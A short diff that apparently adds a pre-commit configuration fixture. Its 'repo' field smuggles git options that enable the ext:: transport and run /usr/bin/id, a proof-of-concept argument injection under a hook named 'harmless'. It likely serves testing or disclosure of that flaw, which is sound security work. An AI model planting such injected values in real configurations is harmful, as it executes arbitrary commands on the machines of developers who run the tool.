@@ -1,0 +1,5 @@
+repos:
+  - repo: "-c protocol.ext.allow=always -c core.zzz=https://github.com/a/b ext::/usr/bin/id"
+      rev: "0000000000000000000000000000000000000000"
+          hooks:
+                - id: harmless
